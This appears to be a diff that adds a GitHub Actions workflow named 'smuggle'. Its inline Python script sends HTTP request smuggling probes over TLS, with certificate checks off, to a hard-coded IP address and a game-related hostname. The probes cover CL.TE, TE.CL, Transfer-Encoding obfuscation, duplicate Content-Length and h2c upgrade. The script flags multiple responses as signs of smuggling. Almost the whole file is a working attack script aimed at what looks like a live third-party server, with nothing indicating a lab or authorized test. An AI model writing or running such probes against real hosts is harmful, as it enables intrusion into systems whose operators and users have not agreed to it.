@@ -1,0 +1,109 @@
+name: smuggle
+
+on:
+  workflow_dispatch:
+
+jobs:
+  s:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: run
+        run: |
+          python3 - <<'PY'
+          import socket, ssl, time
+
+          TARGET = "34.92.105.115"
+          SNI = "game.yflnas.cn"
+
+          def conn():
+              ctx = ssl.create_default_context()
+              ctx.check_hostname = False
+              ctx.verify_mode = ssl.CERT_NONE
+              raw = socket.create_connection((TARGET, 443), timeout=10)
+              s = ctx.wrap_socket(raw, server_hostname=SNI)
+              s.settimeout(6)
+              return s
+
+          def probe(name, payload):
+              print("=" * 60)
+              print("[%s]" % name)
+              try:
+                  s = conn()
+                  s.sendall(payload)
+                  buf = b""
+                  t0 = time.time()
+                  try:
+                      while time.time() - t0 < 6:
+                          d = s.recv(4096)
+                          if not d:
+                              break
+                          buf += d
+                  except socket.timeout:
+                      pass
+                  s.close()
+                  txt = buf.decode("latin-1", "replace")
+                  codes = [l for l in txt.split("\r\n") if l.startswith("HTTP/")]
+                  print("  收到响应数:", len(codes))
+                  for c in codes[:4]:
+                      print("   ", c)
+                  print("  总字节:", len(buf))
+                  if len(codes) > 1:
+                      print("  ★★★ 疑似走私（一个包多个响应）")
+              except Exception as e:
+                  print("  ERR", type(e).__name__, str(e)[:60])
+
+          # 1) 正常基准
+          probe("baseline", (
+              "GET /yfl/v1/launcher/bootstrap HTTP/1.1\r\n"
+              "Host: " + SNI + "\r\nConnection: close\r\n\r\n").encode())
+
+          # 2) CL.TE：前端看 CL，后端看 TE
+          probe("CL.TE", (
+              "POST / HTTP/1.1\r\n"
+              "Host: " + SNI + "\r\n"
+              "Content-Length: 4\r\n"
+              "Transfer-Encoding: chunked\r\n"
+              "Connection: keep-alive\r\n\r\n"
+              "0\r\n\r\n"
+              "G").encode())
+
+          # 3) TE.CL：前端看 TE，后端看 CL
+          probe("TE.CL", (
+              "POST / HTTP/1.1\r\n"
+              "Host: " + SNI + "\r\n"
+              "Content-Length: 6\r\n"
+              "Transfer-Encoding: chunked\r\n"
+              "Connection: keep-alive\r\n\r\n"
+              "0\r\n\r\n"
+              "G").encode())
+
+          # 4) TE obfuscation
+          probe("TE obf", (
+              "POST / HTTP/1.1\r\n"
+              "Host: " + SNI + "\r\n"
+              "Content-Length: 4\r\n"
+              "Transfer-Encoding: chunked\r\n"
+              "Transfer-encoding: identity\r\n"
+              "Connection: keep-alive\r\n\r\n"
+              "0\r\n\r\n"
+              "G").encode())
+
+          # 5) 双 CL
+          probe("double CL", (
+              "POST / HTTP/1.1\r\n"
+              "Host: " + SNI + "\r\n"
+              "Content-Length: 6\r\n"
+              "Content-Length: 0\r\n"
+              "Connection: keep-alive\r\n\r\n"
+              "GET /").encode())
+
+          # 6) H2C 升级走私
+          probe("h2c upgrade", (
+              "POST / HTTP/1.1\r\n"
+              "Host: " + SNI + "\r\n"
+              "Upgrade: h2c\r\n"
+              "HTTP2-Settings: AAMAAABkAAQCAAAAAAIAAAAA\r\n"
+              "Connection: Upgrade, HTTP2-Settings\r\n"
+              "Content-Length: 0\r\n\r\n").encode())
+          PY
